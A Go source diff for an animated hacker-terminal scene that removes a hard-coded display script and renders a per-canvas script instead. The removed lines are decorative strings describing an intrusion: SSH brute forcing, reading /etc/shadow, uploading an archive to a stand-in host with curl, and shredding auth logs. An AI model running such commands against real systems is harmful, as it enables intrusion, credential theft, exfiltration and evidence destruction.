@@ -22,37 +22,6 @@ var Scene = kit.Scene{
 	Draw:   drawTerminal,
 }
 
-type termLine struct {
-	kind byte // 'c' typed command, 'o' output, 'w' warning
-	text string
-}
-
-// termScript is the intrusion. Every line fits 36 glyphs, so a 38-column
-// terminal never clips one.
-var termScript = []termLine{
-	{'c', "nmap -sS 10.27.0.0/24"},
-	{'o', "22/tcp   open  ssh"},
-	{'o', "443/tcp  open  https"},
-	{'o', "8080/tcp open  unknown"},
-	{'c', "hydra -l admin -P rockyou.txt"},
-	{'w', "[ATTEMPT 4118/9000] ........"},
-	{'o', "[22][ssh] login: admin pw: hunter2"},
-	{'c', "ssh admin@10.27.0.5"},
-	{'o', "Welcome to SENTINEL-OS 4.2"},
-	{'c', "sudo -l"},
-	{'w', "(ALL) NOPASSWD: ALL"},
-	{'c', "cat /etc/shadow | head -3"},
-	{'o', "root:$6$9fK..:19250:0:99999"},
-	{'c', "tar czf evidence.tgz /var/vault"},
-	{'o', "a /var/vault/ghost.bin"},
-	{'c', "curl -T evidence.tgz drop.onion"},
-	{'o', "100% [=========>] 8.1k/s"},
-	{'c', "shred -u /var/log/auth.log"},
-	{'w', "TRACE DETECTED // 3 HOPS AWAY"},
-	{'c', "kill -9 $(pidof sentinel)"},
-	{'o', "connection closed by remote host"},
-}
-
 // termCost is how long, in script units, a line takes to appear.
 func termCost(l termLine) float64 {
 	if l.kind == 'c' {
@@ -63,10 +32,11 @@ func termCost(l termLine) float64 {
 
 func drawTerminal(c *kit.Canvas) {
 	pal := c.Pal
+	script := scriptFor(c)
 	m := max(2, c.U*3)
 	kit.Box(c.Back, image.Rect(c.U, c.U, c.W-c.U, c.H-c.U), c.U, pal.Dim)
 	if c.Tiny() {
-		drawTerminalBars(c)
+		drawTerminalBars(c, script.lines)
 		return
 	}
 	area := image.Rect(m, m, c.W-m, c.H-m)
@@ -74,7 +44,7 @@ func drawTerminal(c *kit.Canvas) {
 	step := t.H() + max(1, t.H()/5)
 	y := area.Min.Y
 	if !c.Small() {
-		kit.Text(c.Fore, t, "GHOSTSHELL v2.31 [tty7]", area.Min.X, y, pal.Mid)
+		kit.Text(c.Fore, t, script.header, area.Min.X, y, pal.Mid)
 		y += step
 		kit.Fill(c.Back, image.Rect(area.Min.X, y-t.H()/5, area.Max.X, y-t.H()/5+c.U), pal.Dim)
 		y += max(1, t.H()/5)
@@ -86,7 +56,7 @@ func drawTerminal(c *kit.Canvas) {
 	rows := max(1, (foot-y)/step)
 
 	total := 0.0
-	for _, l := range termScript {
+	for _, l := range script.lines {
 		total += termCost(l)
 	}
 	now := kit.Span(c.P, 0.03, 0.92) * total
@@ -98,7 +68,7 @@ func drawTerminal(c *kit.Canvas) {
 	var vis []shown
 	cursorOn := false
 	at := 0.0
-	for _, l := range termScript {
+	for _, l := range script.lines {
 		d := termCost(l)
 		if now < at {
 			break
@@ -144,17 +114,17 @@ func drawTerminal(c *kit.Canvas) {
 
 // drawTerminalBars stands in for the text on a panel too small to read: rows
 // of lit blocks the width of each line, scrolling up as the script runs.
-func drawTerminalBars(c *kit.Canvas) {
+func drawTerminalBars(c *kit.Canvas, script []termLine) {
 	n := max(1, c.H/2)
-	done := int(kit.Span(c.P, 0.03, 0.92) * float64(len(termScript)))
+	done := int(kit.Span(c.P, 0.03, 0.92) * float64(len(script)))
 	for r := 0; r < n; r++ {
 		i := done - n + r + 1
-		if i < 0 || i >= len(termScript) {
+		if i < 0 || i >= len(script) {
 			continue
 		}
-		w := min(c.W-2, max(1, len(termScript[i].text)*c.W/40))
+		w := min(c.W-2, max(1, len(script[i].text)*c.W/40))
 		col := c.Pal.Mid
-		if termScript[i].kind == 'w' {
+		if script[i].kind == 'w' {
 			col = c.Pal.Warn
 		}
 		kit.Fill(c.Fore, image.Rect(1, r*2, 1+w, r*2+1), col)
